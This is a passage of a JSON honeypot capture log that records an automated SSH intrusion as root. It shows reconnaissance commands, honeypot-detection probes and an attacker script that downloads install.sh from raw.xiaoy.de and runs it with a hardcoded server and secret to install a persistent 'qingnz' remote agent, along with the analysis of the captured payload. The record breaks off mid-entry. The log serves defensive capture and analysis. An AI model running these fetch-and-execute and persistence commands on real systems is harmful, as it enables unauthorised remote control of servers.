+          "RemoteEndpoint": "82.38.134.223:56132",
+          "Url": "https://raw.xiaoy.de/",
+          "Status": "captured",
+          "HttpStatusCode": 200,
+          "BytesCaptured": 5089,
+          "Sha256": "9aebda744409c9744d3c0470d14691200b021d563971e0b3323e0c1ebaa74320",
+          "Path": "/var/log/funnypot/uploads/4976e9c6/20261231201005_downloaded_payload.bin.quarantine",
+          "MetadataPath": "/var/log/funnypot/uploads/4976e9c6/20261231201005_downloaded_payload.bin.quarantine.meta.json",
+          "Analysis": {
+            "FileFormat": "UTF-8/ASCII text",
+            "Summary": "UTF-8/ASCII text | entropy 5.20",
+            "MimeType": "text/plain",
+            "Entropy": 5.196,
+            "IsExecutable": false,
+            "IsLikelyPackedOrEncrypted": false,
+            "MagicBytesHex": "3c21444f43545950452068746d6c3e0a",
+            "NotableStrings": [
+              "\u003Cscript type=\u0022module\u0022 src=\u0022https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092\u0022 integrity=\u0022sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscN",
+              "\u003Ca style=\u0022position: absolute;top: 0;right: 0;\u0022 href=\u0022https://github.com/hunshcn/gh-proxy\u0022\u003E\u003Cimg width=\u0022149\u0022 height=\u0022149\u0022 referrerPolicy=\u0022no-referrer\u0022",
+              "https://github.com/hunshcn/project/releases/download/v0.1.0/example.zip\u003C/p\u003E",
+              "href=\u0022https://github.com/hunshcn/gh-proxy\u0022\u003Ehunshcn/gh-proxy\u003C/a\u003E",
+              "https://github.com/hunshcn/project/archive/v0.1.0.tar.gz\u003C/p\u003E",
+              "https://github.com/hunshcn/project/blob/master/filename\u003C/p\u003E",
+              "https://github.com/hunshcn/project/archive/master.zip\u003C/p\u003E",
+              "src=\u0022https://inews.gtimg.com/newsapp_ls/0/12025455907/0\u0022",
+              "\u003Ca href=\u0022https://hunsh.net/archives/23/\u0022\u003E",
+              "pattern=\u0022^((https|http):\\/\\/)?(github\\.com\\/.\u002B?\\/.\u002B?\\/(?:releases|archive|blob|raw|suites)|((?:raw|gist)\\.(?:githubusercontent|github)\\.com))\\/.\u002B$\u0022 required\u003E",
+              "window.open(location.href.substr(0, location.href.lastIndexOf(\u0027/\u0027) \u002B 1) \u002B document.getElementsByName(\u0027q\u0027)[0].value);",
+              "\u003Cform action=\u0022./\u0022 method=\u0022get\u0022 style=\u0022padding-bottom: 40px\u0022 target=\u0022_blank\u0022 class=\u0022flex\u0022 onsubmit=\u0022toSubmit(event)\u0022\u003E",
+              "\u003Cmeta name=\u0022viewport\u0022 content=\u0022width=device-width,initial-scale=1.0\u0022\u003E",
+              "\u003Cinput class=\u0022block url\u0022 name=\u0022q\u0022 type=\u0022text\u0022 placeholder=\u0022",
+              "\u003Cmeta http-equiv=\u0022X-UA-Compatible\u0022 content=\u0022IE=edge\u0022\u003E",
+              "\u003Cp style=\u0022position: sticky;top: calc(100% - 2.5em);\u0022\u003E",
+              "\u003Clabel class=\u0022block\u0022 style=\u0022width: fit-content\u0022\u003E",
+              "\u003Cinput class=\u0022block btn\u0022 type=\u0022submit\u0022 value=\u0022",
+              "-webkit-transition: 0.2s ease transform;",
+              "\u003Ch1 style=\u0022margin-bottom: 50px\u0022\u003EGitHub",
+              "-moz-transition: 0.2s ease transform;",
+              ".example \u003E p:first-child::before {",
+              "border-bottom: 1px solid #bfbfbf;",
+              "transition: 0.2s ease transform;",
+              "GitHub \u003Ca style=\u0022color: #3294ea\u0022",
+              ".tips \u003E p:first-child::before {",
+              "padding: 10px 10px 10px 5px;",
+              "@media (max-width: 500px) {",
+              "\u003Cdiv class=\u0022tips\u0022\u003E\u003Cp\u003EGitHub",
+              "background-color: #00bfb3;",
+              "data-recalc-dims=\u00221\u0022\u003E\u003C/a\u003E",
+              "justify-content: center;"
+            ],
+            "ExtractedUrls": [
+              "https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092",
+              "https://github.com/hunshcn/gh-proxy",
+              "https://github.com/hunshcn/project/releases/download/v0.1.0/example.zip",
+              "https://github.com/hunshcn/project/archive/v0.1.0.tar.gz",
+              "https://github.com/hunshcn/project/blob/master/filename",
+              "https://github.com/hunshcn/project/archive/master.zip",
+              "https://inews.gtimg.com/newsapp_ls/0/12025455907/0",
+              "https://hunsh.net/archives/23/"
+            ],
+            "ExtractedIpAddresses": [],
+            "SuspiciousIndicators": []
+          }
+        }
+      },
+      {
+        "Timestamp": "2026-12-31T20:10:04.8556839Z",
+        "Event": "payload_capture",
+        "Sequence": 21,
+        "ChannelId": "90e64b83-e605-4642-8d68-421a1d7964e3",
+        "ExchangeId": "4976e9c6590248e7:000004",
+        "Data": {
+          "RemoteEndpoint": "82.38.134.223:56132",
+          "Url": "https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh",
+          "Status": "captured",
+          "HttpStatusCode": 200,
+          "BytesCaptured": 6894,
+          "Sha256": "86534eac6f33a2ac7c560f8cffe292e9230d4450abf99b4244a21bc1a57cca7a",
+          "Path": "/var/log/funnypot/uploads/4976e9c6/20261231201006_install.sh.quarantine",
+          "MetadataPath": "/var/log/funnypot/uploads/4976e9c6/20261231201006_install.sh.quarantine.meta.json",
+          "Analysis": {
+            "FileFormat": "Script (#!/bin/sh)",
+            "Summary": "Script (#!/bin/sh) | entropy 5.52 | indicators: shell-execution:/bin/sh, persistence:systemd, dropper:wget, dropper:curl",
+            "MimeType": "text/x-shellscript",
+            "Shebang": "#!/bin/sh",
+            "Entropy": 5.516,
+            "IsExecutable": true,
+            "IsLikelyPackedOrEncrypted": false,
+            "MagicBytesHex": "23212f62696e2f73680a23203d3d3d3d",
+            "NotableStrings": [
+              "if ! command -v curl \u003E/dev/null 2\u003E\u00261 \u0026\u0026 ! command -v wget \u003E/dev/null 2\u003E\u00261; then",
+              "#!/bin/sh",
+              "NZ_AGENT_URL=\u0022https://github.com/${NZ_REPO}/releases/latest/download/qingnz_${os}_${os_arch}.zip\u0022",
+              "NZ_GH_PROXY_DEFAULT=\u0022https://raw.xiaoy.de/\u0022",
+              ": https://raw.xiaoy.de/",
+              "https://nezha.wiki",
+              "err \u0022Start qingnz service failed, check: systemctl status qingnz\u0022",
+              "_cmd=\u0022curl --max-time 60 -fsSL \\\u0022$_url\\\u0022 -o \\\u0022$_out\\\u0022\u0022",
+              "_cmd=\u0022wget --timeout=60 -O \\\u0022$_out\\\u0022 \\\u0022$_url\\\u0022\u0022",
+              "if command -v wget \u003E/dev/null 2\u003E\u00261; then",
+              "sudo unzip -qo \u0022/tmp/qingnz_${os}_${os_arch}.zip\u0022 -d \u0022$NZ_AGENT_PATH\u0022 \u0026\u0026",
+              "download \u0022$NZ_AGENT_URL\u0022 \u0022/tmp/qingnz_${os}_${os_arch}.zip\u0022",
+              "sudo rm -rf \u0022/tmp/qingnz_${os}_${os_arch}.zip\u0022",
+              ":     /etc/.qingnz/config.yml",
+              "NZ_BASE_PATH=\u0022/etc/.qingnz\u0022",
+              ":   /etc/.qingnz/qingnz",
+              ": /etc/.qingnz",
+              "env=\u0022NZ_UUID=$NZ_UUID NZ_SERVER=$NZ_SERVER NZ_CLIENT_SECRET=$NZ_CLIENT_SECRET NZ_TLS=$NZ_TLS NZ_TEMPERATURE=$NZ_TEMPERATURE NZ_GPU=$NZ_GPU NZ_DISABLE_AUTO_UPDATE=$NZ_DISABLE_AUTO_UPDATE NZ_DISABLE",
+              "sudo \u0022${NZ_AGENT_PATH}\u0022/\u0022${NZ_BIN_NAME}\u0022 service -c \u0022$path\u0022 uninstall \u003E/dev/null 2\u003E\u00261",
+              "#   env NZ_SERVER=xxx NZ_CLIENT_SECRET=xxx [NZ_TLS=true] [NZ_UUID=xxx] ./install.sh",
+              "err \u0022ERROR: sudo is not installed on the system, the action cannot be proceeded.\u0022",
+              "if ! sudo \u0022${NZ_AGENT_PATH}\u0022/\u0022${NZ_BIN_NAME}\u0022 service -c \u0022$path\u0022 start; then",
+              "_cmd=\u0022sudo env $env $NZ_AGENT_PATH/${NZ_BIN_NAME} service -c $path install\u0022",
+              "find \u0022$NZ_AGENT_PATH\u0022 -type f -name \u0022*config*.yml\u0022 | while read -r file; do",
+              "success \u0022qingnz successfully installed at ${NZ_AGENT_PATH}/${NZ_BIN_NAME}\u0022",
+              "err \u0022Missing dependencies:$missing. Please install them and try again.\u0022",
+              "err \u0022Binary ${NZ_AGENT_PATH}/${NZ_BIN_NAME} not found after extraction\u0022",
+              "err \u0022Download qingnz release failed, check your network connectivity (",
+              "sudo \u0022$NZ_AGENT_PATH/${NZ_BIN_NAME}\u0022 service -c \u0022$file\u0022 uninstall",
+              "# ============================================================",
+              ":   qingnz.service (systemd) / qingnz (OpenRC/launchd)",
+              "info \u0022$NZ_AGENT_PATH not found, nothing to uninstall.\u0022"
+            ],
+            "ExtractedUrls": [
+              "https://github.com/$",
+              "https://raw.xiaoy.de/",
+              "https://nezha.wiki"
+            ],
+            "ExtractedIpAddresses": [],
+            "SuspiciousIndicators": [
+              "shell-execution:/bin/sh",
+              "persistence:systemd",
+              "dropper:wget",
+              "dropper:curl"
+            ]
+          }
+        }
+      },
+      {
+        "Timestamp": "2026-12-31T20:10:04.8722838Z",
+        "Event": "command_result",
+        "Sequence": 18,
+        "ChannelId": "90e64b83-e605-4642-8d68-421a1d7964e3",
+        "ExchangeId": "4976e9c6590248e7:000004",
+        "Data": {
+          "RemoteEndpoint": "82.38.134.223:56132",
+          "Username": "root",
+          "MessageNumber": 4,
+          "ShellMessageNumber": 1,
+          "Command": "sh -c \u0027NZ_STATUS=\nNZ_REASON=\nQN=/etc/.qingnz/qingnz\nreport() {\n  printf \u0027\\\u0027\u0027NZ_STATUS=%s\\n\u0027\\\u0027\u0027 \u0022$1\u0022\n  [ -n \u0022${2:-}\u0022 ] \u0026\u0026 printf \u0027\\\u0027\u0027NZ_REASON=%s\\n\u0027\\\u0027\u0027 \u0022$2\u0022\n}\n\n# ---- 1. ??????????????? ----\nif [ -x \u0022$QN\u0022 ] || command -v qingnz \u003E/dev/null 2\u003E\u00261 || \\\n   [ -f /etc/systemd/system/qingnz.service ] || [ -x /etc/init.d/qingnz ]; then\n  report \u0022?????????\u0022\n  exit 0\nfi\n\n# ---- 2. ???????????? ----\nos=$(uname -s 2\u003E/dev/null)\n[ \u0022$os\u0022 = \u0022Linux\u0022 ] || { report \u0022????????????\u0022 \u0022??????????????????:$os\u0022; exit 0; }\narch=$(uname -m 2\u003E/dev/null)\ncase \u0022$arch\u0022 in\n  amd64|x86_64|i386|i686|aarch64|arm64|arm*|s390x|riscv64|mips|mipsel|mipsle|loongarch64) ;;\n  *) report \u0022????????????\u0022 \u0022??????????????????:$arch\u0022; exit 0 ;;\nesac\nif [ \u0022$(id -u)\u0022 != \u00220\u0022 ] \u0026\u0026 ! command -v sudo \u003E/dev/null 2\u003E\u00261; then\n  report \u0022????????????\u0022 \u0022???root??????sudo\u0022\n  exit 0\nfi\n\n# ---- 2.5 ???????????? ----\n# ???????????????0=??????1=?????????2=????????????????????????????????? curl/wget ????????????\n# ?????????????????????????????????????????? raw.xiaoy.de:443 ???????????????\n# DNS ?????????????????? SSH????????????????????????????????????????????????\nnet_probe() {\n  if command -v getent \u003E/dev/null 2\u003E\u00261; then\n    getent hosts raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n    nslookup raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v host \u003E/dev/null 2\u003E\u00261; then\n    host raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || return 1\n  fi\n  if command -v curl \u003E/dev/null 2\u003E\u00261; then\n    curl -fsS -o /dev/null --max-time 10 https://raw.xiaoy.de/ \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v wget \u003E/dev/null 2\u003E\u00261; then\n    wget -q -T 10 -O /dev/null https://raw.xiaoy.de/ \u003E/dev/null 2\u003E\u00261 || return 1\n  elif command -v nc \u003E/dev/null 2\u003E\u00261; then\n    nc -w 5 -z raw.xiaoy.de 443 \u003E/dev/null 2\u003E\u00261 || return 1\n  else\n    return 2\n  fi\n  return 0\n}\n# ??????????????????????????????????????????????????????\ndns_ok=1\nif command -v getent \u003E/dev/null 2\u003E\u00261; then\n  getent hosts raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || dns_ok=0\nelif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n  nslookup raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || dns_ok=0\nelif command -v host \u003E/dev/null 2\u003E\u00261; then\n  host raw.xiaoy.de \u003E/dev/null 2\u003E\u00261 || dns_ok=0\nfi\nif [ \u0022$dns_ok\u0022 = 0 ]; then\n  report \u0022?????????\u0022 \u0022??????????????????\u0022\n  exit 0\nfi\nnet_probe\nnprc=$?\nif [ \u0022$nprc\u0022 = 1 ]; then\n  report \u0022?????????\u0022 \u0022???????????? raw.xiaoy.de:443\u0022\n  exit 0\nfi\n\n# ---- 3. ??????????????????????????? ----\nmissing=\u0022\u0022\nfor d in unzip grep; do\n  command -v \u0022$d\u0022 \u003E/dev/null 2\u003E\u00261 || missing=\u0022$missing $d\u0022\ndone\nif ! command -v curl \u003E/dev/null 2\u003E\u00261 \u0026\u0026 ! command -v wget \u003E/dev/null 2\u003E\u00261; then\n  missing=\u0022$missing curl\u0022\nfi\nif [ -n \u0022$missing\u0022 ]; then\n  if command -v apt-get \u003E/dev/null 2\u003E\u00261; then\n    DEBIAN_FRONTEND=noninteractive apt-get update -qq \u003E/dev/null 2\u003E\u00261\n    DEBIAN_FRONTEND=noninteractive apt-get install -y -qq unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v dnf \u003E/dev/null 2\u003E\u00261; then\n    dnf install -y -q unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v yum \u003E/dev/null 2\u003E\u00261; then\n    yum install -y -q unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v apk \u003E/dev/null 2\u003E\u00261; then\n    apk add --no-cache -q unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v zypper \u003E/dev/null 2\u003E\u00261; then\n    zypper -nq install unzip curl grep \u003E/dev/null 2\u003E\u00261\n  elif command -v pacman \u003E/dev/null 2\u003E\u00261; then\n    pacman -Sy --noconfirm --needed unzip curl grep \u003E/dev/null 2\u003E\u00261\n  else\n    report \u0022??????\u0022 \u0022????????????($missing )????????????????????????\u0022\n    exit 0\n  fi\n  still=\u0022\u0022\n  for d in unzip grep; do\n    command -v \u0022$d\u0022 \u003E/dev/null 2\u003E\u00261 || still=\u0022$still $d\u0022\n  done\n  if ! command -v curl \u003E/dev/null 2\u003E\u00261 \u0026\u0026 ! command -v wget \u003E/dev/null 2\u003E\u00261; then\n    still=\u0022$still curl/wget\u0022\n  fi\n  if [ -n \u0022$still\u0022 ]; then\n    # ???????????????????????????????????????????????????????????????/????????? SSH??????\n    # ????????????????????????????????????????????????????????????\n    net_probe\n    nprc=$?\n    if [ \u0022$nprc\u0022 = 1 ]; then\n      report \u0022?????????\u0022 \u0022?????????????????????($still )\u0022\n    elif [ \u0022$nprc\u0022 = 2 ]; then\n      report \u0022?????????\u0022 \u0022?????????????????????($still )\u0022\n    else\n      report \u0022??????\u0022 \u0022????????????????????????($still )\u0022\n    fi\n    exit 0\n  fi\nfi\n\n# ---- 3.5 ???????????????????????????????????? ----\n# ???????????? DNS ????????????????????? SSH?????????????????????????????????????????????????????????\n# ?????????????????????????????????????????????????????????????????????????????????????????????\nnet_probe\nnprc=$?\nif [ \u0022$nprc\u0022 = 1 ]; then\n  report \u0022?????????\u0022 \u0022???????????? raw.xiaoy.de:443\u0022\n  exit 0\nfi\n\n# ---- 4. ??????????????????????????? ----\ncd /tmp 2\u003E/dev/null || cd / || true\nrm -f qingnz.sh\nif command -v curl \u003E/dev/null 2\u003E\u00261; then\n  curl -L --max-time 60 -sS https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh -o qingnz.sh \u003E/dev/null 2\u003E\u00261\nelse\n  wget -q -T 60 -O qingnz.sh https://raw.xiaoy.de/https://raw.githubusercontent.com/qingdeng888/nzagent/main/script/install.sh \u003E/dev/null 2\u003E\u00261\nfi\nif [ ! -s qingnz.sh ]; then\n  # ????????????/???????????????????????? SSH?????????????????????????????????????????????\n  report \u0022?????????\u0022 \u0022????????????????????????\u0022\n  exit 0\nfi\nchmod \u002Bx qingnz.sh\n\nenv NZ_SERVER=nz.xiaoy.de:443 NZ_TLS=true NZ_CLIENT_SECRET=ZW3l4Yk1fHb3UhVhsm5NyEfcHMTcQA5h NZ_TEMPERATURE=true NZ_GH_PROXY=https://raw.xiaoy.de/ ./qingnz.sh \u003C /dev/null \u003E /tmp/qingnz_install.log 2\u003E\u00261\nrc=$?\nif [ \u0022$rc\u0022 -ne 0 ]; then\n  # ???????????????????????? release zip?????????????????????????????????????????????????????????\n  net_probe\n  nprc=$?\n  if [ \u0022$nprc\u0022 = 1 ]; then\n    report \u0022?????????\u0022 \u0022???????????????????????????\u0022\n  elif [ \u0022$nprc\u0022 = 2 ]; then\n    report \u0022?????????\u0022 \u0022???????????????????????????\u0022\n  else\n    report \u0022??????\u0022 \u0022?????????????????????$rc\u0022\n  fi\n  exit 0\nfi\n\n# ---- 5. ???????????? ----\nif [ -x \u0022$QN\u0022 ] || command -v qingnz \u003E/dev/null 2\u003E\u00261; then\n  report \u0022??????\u0022\nelse\n  report \u0022??????\u0022 \u0022???????????????????????????\u0022\nfi\nexit 0\n\u0027",
+          "Response": "Input too long (max 4096 chars) - connection terminated.",
+          "ResponseSource": "input validation",
+          "FailedCommand": true,
+          "ResponseDurationMs": 24,
+          "BlockedOperation": true,
+          "StandardErrorRatio": 1,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-31T20:10:04.8905782Z",
+        "Event": "shell_session_end",
+        "Sequence": 19,
+        "ChannelId": "90e64b83-e605-4642-8d68-421a1d7964e3",
+        "Data": {
+          "RemoteEndpoint": "82.38.134.223:56132",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "BlockedCommand",
+          "DurationSeconds": 37.7381264
+        }
+      },
+      {
+        "Timestamp": "2026-12-31T20:10:09.318355Z",
+        "Event": "session_end",
+        "Sequence": 22,
+        "Data": {
+          "RemoteEndpoint": "82.38.134.223:56132",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 42.1659003
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 8259,
+    "CommandCount": 4,
+    "Commands": [
+      {
+        "Sequence": 5,
+        "ChannelId": "359f3fd5-e118-41aa-8815-1f25544898ab",
+        "ExchangeId": "4976e9c6590248e7:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "printf \u0027%s\\n\u0027 \\\n\u0022kernel=$(uname -s 2\u003E/dev/null)\u0022 \\\n\u0022arch=$(uname -m 2\u003E/dev/null)\u0022 \\\n\u0022distro=$( . /etc/os-release 2\u003E/dev/null \u0026\u0026 printf \u0027%s\u0027 \u0022${PRETTY_NAME:-$ID}\u0022 )\u0022 \\\n\u0022host=$(uname -n 2\u003E/dev/null)\u0022 \\\n\u0022login=$(id -un 2\u003E/dev/null)\u0022 \\\n\u0022uid=$(id -u 2\u003E/dev/null)\u0022",
+        "Timestamp": "2026-12-31T20:09:35.4460012Z",
+        "CommandSequenceLatencyMs": 33,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 52,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-31T20:09:35.4671536Z",
+        "Response": "kernel=Linux\r\narch=x86_64\r\ndistro=OmegaBlack Compute OS 6.0\r\nhost=omegablack\r\nlogin=root\r\nuid=0",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1082 System Information Discovery",
+        "InferredObjective": "Profile host hardware capabilities, CPU cores, RAM, and distribution baseline"
+      },
+      {
+        "Sequence": 9,
+        "ChannelId": "0dcec680-5370-4efd-8243-e972d234ea3c",
+        "ExchangeId": "4976e9c6590248e7:000002",
+        "MessageNumber": 2,
+        "ShellMessageNumber": 1,
+        "Command": "printf \u0027%s\u0027 \u0027HP_MARKER_9f3a\u0027 \u003E /etc/.hp_8109181796a5 2\u003E/dev/null; printf \u0027%s\u0027 \u0027HP_MARKER_9f3a\u0027 \u003E /opt/.hp_8109181796a5 2\u003E/dev/null; printf \u0027%s\u0027 \u0027HP_MARKER_9f3a\u0027 \u003E /tmp/.hp_8109181796a5 2\u003E/dev/null; printf \u0027%s\u0027 \u0027HP_MARKER_9f3a\u0027 \u003E /var/tmp/.hp_8109181796a5 2\u003E/dev/null; printf \u0027%s\u0027 \u0027HP_MARKER_9f3a\u0027 \u003E /root/.hp_8109181796a5 2\u003E/dev/null; dd if=/dev/zero of=\u0027/tmp/.hpz_8109181796a5\u0027 bs=1024 count=64 2\u003E/dev/null; printf \u0027%s\\n\u0027 \u0022hp_read=$(cat \u0027/tmp/.hp_8109181796a5\u0027 2\u003E/dev/null)\u0022 \\\n\u0022hp_readsize=$(wc -c \u003C \u0027/tmp/.hp_8109181796a5\u0027 2\u003E/dev/null | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_big=$(wc -c \u003C \u0027/tmp/.hpz_8109181796a5\u0027 2\u003E/dev/null | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_proc1_comm=$(cat /proc/1/comm 2\u003E/dev/null)\u0022 \\\n\u0022hp_proc1_exe=$(test -e /proc/1/exe \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_uptime=$(test -r /proc/uptime \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_bootid=$(test -r /proc/sys/kernel/random/boot_id \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_ns=$(test -e /proc/self/ns/mnt \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_devnull=$(test -c /dev/null \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_devzero=$(test -c /dev/zero \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_etc=$(ls /etc 2\u003E/dev/null | wc -l | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_bin=$(ls /bin 2\u003E/dev/null | wc -l | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_usrbin=$(ls /usr/bin 2\u003E/dev/null | wc -l | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_etcsystemd=$(test -d /etc/systemd \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_runsystemd=$(test -d /run/systemd/system \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_systemctl=$(command -v systemctl 2\u003E/dev/null)\u0022 \\\n\u0022hp_sysrun=$(systemctl is-system-running 2\u003E/dev/null | head -1)\u0022 \\\n\u0022hp_lsblk=$(lsblk 2\u003E/dev/null | wc -l | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_kthreadd=$(cat /proc/[0-9]*/comm 2\u003E/dev/null | grep -cx kthreadd)\u0022 \\\n\u0022hp_pslines=$(ps 2\u003E/dev/null | wc -l | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_typels=$(command -v ls 2\u003E/dev/null)\u0022 \\\n\u0022hp_lsexists=$(test -e /bin/ls \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_lsrc=$(/bin/ls / \u003E/dev/null 2\u003E\u00261; echo $?)\u0022 \\\n\u0022hp_falserc=$(/bin/false 2\u003E/dev/null; echo $?)\u0022 \\\n\u0022hp_printf=$(printf \u0027%-8s\u0027 curl)\u0022 \\\n\u0022hp_hostkey=$(ls /etc/ssh/ssh_host_* 2\u003E/dev/null | wc -l | tr -d \u0027 \u0027)\u0022 \\\n\u0022hp_psk=$(cat /proc/[0-9]*/comm 2\u003E/dev/null | grep -cE \u0027^(kswpad|pewjwvczuz|xmrig|minerd)$\u0027)\u0022 \\\n\u0022hp_kswpad=$(test -e /etc/kswpad \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_gccsh=$(test -e /etc/cron.hourly/gcc.sh \u0026\u0026 echo 1 || echo 0)\u0022 \\\n\u0022hp_date=$(date \u002B%s 2\u003E/dev/null)\u0022\n",
+        "Timestamp": "2026-12-31T20:09:41.6037759Z",
+        "CommandSequenceLatencyMs": 43,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "systemd",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "local_forward",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 512,
+        "AssetValuePerceptionScore": 40,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-31T20:09:49.1144867Z",
+        "Response": "hp_read=HP_MARKER_9f3a\r\nhp_readsize=14\r\nhp_big=65536\r\nhp_proc1_comm=init\r\nhp_proc1_exe=1\r\nhp_uptime=1\r\nhp_bootid=1\r\nhp_ns=1\r\nhp_devnull=1\r\nhp_devzero=1\r\nhp_etc=142\r\nhp_bin=128\r\nhp_usrbin=1143\r\nhp_etcsystemd=0\r\nhp_runsystemd=0\r\nhp_systemctl=\r\nhp_sysrun=\r\nhp_lsblk=5\r\nhp_kthreadd=1\r\nhp_pslines=4\r\nhp_typels=/bin/ls\r\nhp_lsexists=1\r\nhp_lsrc=0\r\nhp_falserc=1\r\nhp_printf=curl    \r\nhp_hostkey=4\r\nhp_psk=1\r\nhp_kswpad=0\r\nhp_gccsh=0\r\nhp_date=1770000000",
+        "ResponseDurationMs": 7508,
+        "PromptTokens": 4531,
+        "CompletionTokens": 305,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 1.51,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Persistence",
+          "Command and Control"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      },
+      {
+        "Sequence": 13,
+        "ChannelId": "e2ee34b8-4ad0-46c5-8e52-ea47bf3c95b8",
+        "ExchangeId": "4976e9c6590248e7:000003",
+        "MessageNumber": 3,
+        "ShellMessageNumber": 1,
+        "Command": "rm -f \u0027/opt/.hp_8109181796a5\u0027 \u0027/tmp/.hp_8109181796a5\u0027 \u0027/var/tmp/.hp_8109181796a5\u0027 \u0027/root/.hp_8109181796a5\u0027 \u0027/etc/.hp_8109181796a5\u0027 \u0027/tmp/.hpz_8109181796a5\u0027\n",
+        "Timestamp": "2026-12-31T20:09:52.3833601Z",
+        "CommandSequenceLatencyMs": 26,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 8,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-31T20:09:53.5861085Z",
+        "Response": "",
+        "ResponseDurationMs": 1201,
+        "PromptTokens": 3362,
+        "CompletionTokens": 4,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.25,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 17,
+        "ChannelId": "90e64b83-e605-4642-8d68-421a1d7964e3",
+        "ExchangeId": "4976e9c6590248e7:000004",
+        "MessageNumber": 4,
+        "ShellMessageNumber": 1,
